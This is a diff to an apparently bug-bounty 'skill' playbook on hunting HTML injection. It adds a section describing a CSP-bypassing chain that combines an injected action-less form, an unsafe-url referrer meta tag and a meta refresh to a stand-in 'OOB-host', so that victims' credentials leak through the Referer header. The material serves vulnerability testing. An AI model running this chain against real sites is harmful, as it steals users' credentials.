@@ -2,7 +2,7 @@
 name: hunt-html-injection
 description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss."
 sources: hackerone_public, public_research
-report_count: 6
+report_count: 7
 ---
 
 ## What is HTML Injection
@@ -60,3 +60,14 @@ Confirmed when your injected tag appears in the response body with literal `<` a
 - XSS: `<script>alert(1)</script>` executes JavaScript.
 
 Some WAFs block `<script>` but pass `<b>` or `<img>` — start with non-script tags, then escalate.
+
+## CSP-resistant form injection (no script execution needed)
+
+When a strict CSP blocks every script gadget, HTML injection into a login-style page can still leak credentials, because `form-action` is a separate directive from `default-src`/`script-src` and is commonly left unset or scoped to `'self'`; a `<meta http-equiv="refresh">` navigation is also unaffected by CSP. Pattern, generalised from PortSwigger Research's "Blind trust: stealing credentials through CSP" (Gareth Heyes, 11 Nov 2026, <https://portswigger.net/research/blind-trust-stealing-credentials-through-csp>):
+
+1. Check the page's effective CSP for `form-action`; if absent (inherits nothing) or `'self'`, injected forms can submit without violating the policy.
+2. Inject a `<form>` with no `action` attribute, so it submits as a GET back to the same URL, carrying the victim's credential fields in the query string once filled in.
+3. Add a second-stage payload (e.g. via a same-named hidden field/textarea) that sets `<meta name="referrer" content="unsafe-url">` and a delayed `<meta http-equiv="refresh" content="...;url=https://OOB-host/">`.
+4. On submit, the credential-bearing URL is reflected back as live markup; the referrer policy forces the full URL (including the query string) into the `Referer` header of the subsequent refresh navigation, which an out-of-band listener captures.
+
+Confirm the chain only via an OOB collaborator receiving the Referer with the credential marker — not a same-browser observation. Chains to `hunt-csp-bypass`-style notes inside `hunt-xss` and to `hunt-ato`.
